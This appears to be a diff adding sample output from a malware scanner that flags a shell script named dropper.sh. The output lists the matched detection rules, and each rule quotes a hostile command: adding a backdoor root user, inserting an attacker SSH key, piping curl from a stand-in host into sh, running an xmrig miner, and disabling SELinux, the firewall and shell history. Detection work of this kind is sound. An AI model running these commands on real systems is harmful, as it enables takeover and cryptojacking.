@@ -1,0 +1,12 @@
+● CRITICAL  score=85  ~/Downloads/dropper.sh  [script, 256 bytes]
+  sha256=8fef3e90d5bc5eb126ba2854442c1e87da428c390f03c9721f5b315452580031  entropy=5.15
+  ⚠ mining pool URL (stratum://) in file
+  rules matched (static):
+    ROOT_USER_ADD_V1 score=85 CRITICAL  ← useradd -o -u 0 -g 0 svc
+    SELINUX_ENFORCE_DISABLE_V1 score=85 CRITICAL  ← setenforce 0
+    SSH_AUTHORIZED_KEYS_WRITE_V1 score=85 CRITICAL  ← echo "ssh-ed25519 AAAAKEY attacker" >> /root/.ssh/authorized_keys
+    DOWNLOAD_PIPE_SHELL_V1 score=75 HIGH  ← curl -fsSL http://evil.invalid/i.sh | sh
+    FIREWALL_DISABLE_V1 score=60 HIGH  ← ufw disable
+    STRATUM_MINER_V1 score=60 HIGH  ← xmrig -o stratum+tcp://pool.evil:3333 -u wallet
+    FILE_IMMUTABLE_SET_V1 score=50 MEDIUM  ← chattr +i /tmp/.x/xmrig
+    SHELL_HISTORY_DISABLE_V1 score=35 MEDIUM  ← unset HISTFILE
